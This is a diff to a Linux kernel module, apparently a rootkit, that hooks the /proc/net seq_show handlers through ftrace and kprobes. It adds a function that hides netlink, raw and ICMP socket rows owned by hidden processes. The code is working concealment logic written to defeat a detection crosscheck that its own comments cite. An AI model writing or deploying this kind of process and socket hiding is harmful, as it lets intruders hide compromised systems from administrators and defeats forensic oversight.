@@ -5,6 +5,7 @@
 #include "../ftrace/hook_helper.h"
 #include <linux/unix_diag.h>
 #include "../include/audit.h"
+#include "../include/hidden_pids.h"
 #include "../include/selfdefense.h"
 #include <net/af_unix.h>
 #include <net/inet_hashtables.h>
@@ -1205,19 +1206,54 @@ static notrace asmlinkage long hooked_icmp_seq_show(struct seq_file *seq,
         return 0;
     return orig_icmp_seq_show(seq, v);
 }
+/* Owner-pid test for netlink rows. The inode table (scan_task_sockets)
+ * snapshots a hidden task's socket inodes only at hide time and at each
+ * seq_start; a netlink socket CREATED after the owner hid is not in it,
+ * so a hidden daemon's route/uevent monitor still shows in
+ * /proc/net/netlink (confirmed by red_procfs_net_netlink_pid_crossref,
+ * loop 51135395452: netlink_pids stayed 15 while /proc pids dropped by
+ * 2). Match the owning file's f_owner pid against the hidden-pid set. */
+static notrace bool netlink_owner_hidden(struct sock *sk)
+{
+    struct socket *sock;
+    struct file *filp;
+    struct fown_struct *fown;
+    struct pid *fpid;
+    pid_t pid;
+
+    sock = READ_ONCE(sk->sk_socket);
+    if (!sock)
+        return false;
+    filp = READ_ONCE(sock->file);
+    if (!filp)
+        return false;
+    rcu_read_lock();
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6,12,0)
+    /* 6.3+ made file.f_owner a pointer (fown_struct allocated on demand). */
+    fown = rcu_dereference(filp->f_owner);
+    fpid = fown ? rcu_dereference(fown->pid) : NULL;
+#else
+    /* Older kernels embed the fown_struct directly. */
+    fpid = rcu_dereference(filp->f_owner.pid);
+#endif
+    pid = fpid ? pid_vnr(fpid) : 0;
+    rcu_read_unlock();
+    if (pid <= 0)
+        return false;
+    return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
+}
 /* KP-P4: /proc/net/netlink lists netlink sockets (portid, inode, uid).
- * A hidden process monitoring routes/uevents would leak there. Same
- * inode test, same contract. */
+ * A hidden process monitoring routes/uevents would leak there. Inode
+ * test plus owner-pid test (see netlink_owner_hidden). */
 static notrace asmlinkage long hooked_netlink_seq_show(struct seq_file *seq,
                                                        void *v)
 {
     struct sock *sk = v;
-
     if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE) {
         nch_scan_hidden_process_sockets(); /* fresh inode table, see packet */
         return orig_netlink_seq_show(seq, v);
     }
-    if (packet_sock_hidden(sk))
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
         return 0;
     return orig_netlink_seq_show(seq, v);
 }
@@ -1521,7 +1557,9 @@ static int hook_raw_seq_show_kp(struct pt_regs *regs)
         nch_scan_hidden_process_sockets();
         return 0;
     }
-    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
+        return NCH_HIDE_ZERO;
+    return 0;
 }
 /* KP-P3 kprobe backend: ping_v4/v6_seq_show(seq, v) — v in si (arg 2),
  * a struct sock * (ping_get_idx/ping_get_next return the sock
@@ -1537,7 +1575,9 @@ static int hook_icmp_seq_show_kp(struct pt_regs *regs)
         nch_scan_hidden_process_sockets();
         return 0;
     }
-    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
+        return NCH_HIDE_ZERO;
+    return 0;
 }
 /* KP-P4 kprobe backend: netlink_seq_show(seq, v) — v in si (arg 2).
  * dx was garbage: packet_sock_hidden dereferenced it — kernel NULL
@@ -1553,7 +1593,9 @@ static int hook_netlink_seq_show_kp(struct pt_regs *regs)
         nch_scan_hidden_process_sockets();
         return 0;
     }
-    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
+        return NCH_HIDE_ZERO;
+    return 0;
 }
 
 /* P6 phase 7: inet_bind port-guard on the kprobe backend. C-ABI entry
